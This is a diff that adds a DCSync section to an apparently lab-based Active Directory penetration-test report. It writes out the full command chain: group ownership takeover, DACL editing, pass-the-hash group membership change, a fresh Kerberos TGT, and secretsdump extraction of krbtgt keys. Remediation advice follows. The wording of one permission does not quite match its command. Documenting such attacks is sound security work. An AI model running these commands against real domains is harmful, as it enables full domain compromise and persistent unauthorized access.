@@ -1309,5 +1309,127 @@ Evidence/Screenshots/14-Group-Membership-Modification/01-net-rpc-group-addmem.pn
 
 Evidence/Screenshots/14-Group-Membership-Modification/02-arly-membership-verified.png
 
+### 5.16 DCSync
+
+#### Objective
+
+Escalate privileges by exploiting ownership and DACL permissions on the Office Admin group, adding Arly Petronille to the group, and using the resulting replication privileges to perform DCSync against the Domain Controller.
+
+#### Methodology
+
+#### 1. Obtaining Ownership of Office Admin**
+
+Arly Petronille was made the owner of the Office Admin group through the WriteOwner exploitation documented in the previous section.
+
+The ownership modification was performed using:
+
+```bash
+impacket-owneredit -action write -new-owner arly.petronille -target "Office Admin" -dc-ip 192.168.1.204 lab.local/arly.petronille
+```
+
+#### 2. Modifying the Group DACL
+
+After obtaining ownership, I used Impacket's `dacledit.py` to grant Arly the Self-Membership permission on the Office Admin group.
+
+```bash
+impacket-dacledit \
+-action write \
+-rights WriteMembers \
+-principal arly.petronille \
+-target-dn "CN=Office Admin,CN=Users,DC=lab,DC=local" \
+-k -no-pass \
+-dc-ip 192.168.1.204 \
+lab.local/arly.petronille
+```
+
+I then inspected the modified DACL to verify the new ACE:
+
+```bash
+impacket-dacledit -action read -k -no-pass -dc-ip 192.168.1.204 lab.local/arly.petronille -target-dn "CN=Office Admin,CN=Users,DC=lab,DC=local"
+```
+
+The output showed an object-specific ACE granting Arly `ReadProperty` and `WriteProperty` on the Self-Membership attribute.
+
+#### 3. Adding Arly to Office Admin**
+
+I used BloodyAD with Arly's NT hash to modify the group's membership:
+
+```bash
+bloodyAD --host 192.168.1.204 -d lab.local -u arly.petronille -p ':REDACTED_NT_HASH' add groupMember "Office Admin" arly.petronille
+```
+
+The membership change was verified on the Domain Controller:
+
+```powershell
+Get-ADGroupMember -Identity "Office Admin"
+```
+
+#### 4. Obtaining a Fresh Kerberos TGT**
+
+After the membership modification, I destroyed the previous Kerberos ticket cache:
+
+```bash
+kdestroy
+```
+
+I then requested a fresh TGT using Arly's NT hash:
+
+```bash
+getTGT.py -hashes :REDACTED_NT_HASH lab.local/arly.petronille
+```
+
+Set the new cache:
+
+```bash
+export KRB5CCNAME=arly.petronille.ccache
+```
+
+Verify the ticket:
+
+```bash
+klist
+```
+
+#### 5. Performing DCSync
+
+Finally, I used Impacket's `secretsdump.py` to request the `krbtgt` account's secrets through the DRSUAPI replication interface.
+
+```bash
+secretsdump.py -k -no-pass -dc-ip 192.168.1.204 -just-dc-user krbtgt lab.local/arly.petronille@WIN-Q659KV937IK.lab.local
+```
+
+#### Findings
+
+The DCSync operation completed successfully.
+
+The output confirmed:
+
+- Successful use of the DRSUAPI replication method.
+- Retrieval of the krbtgt account's NT hash.
+- Retrieval of AES-256, AES-128 and DES Kerberos keys.
+
+All sensitive hashes and encryption keys were redacted from the public evidence.
+
+#### Security Implications
+
+This attack chain demonstrated how excessive ownership and access-control permissions can lead to unauthorized group membership modification and ultimately Active Directory replication.
+
+Compromise of the krbtgt account's secret material can enable Golden Ticket attacks, potentially allowing persistent domain-level access.
+
+#### Remediation
+
+- Restrict ownership modification and DACL modification permissions on privileged groups.
+- Regularly audit group membership and object-specific ACEs.
+- Restrict replication privileges to authorized accounts and Domain Controllers.
+- Monitor suspicious DCSync activity.
+- Rotate the krbtgt password twice following a confirmed compromise, allowing replication to complete between rotations.
+
+#### Evidence
+
+- `Evidence/Command-Output/08-office-admin-owner-modification.txt`
+- `Evidence/Command-Output/09-dcsync-krbtgt.txt`
+- `Evidence/Screenshots/15-WriteOwner/01-office-admin-owner-modification.png`
+- `Evidence/Screenshots/16-DCSync/01-dcsync-krbtgt.png`
+
 ## 6. Conclusion
 
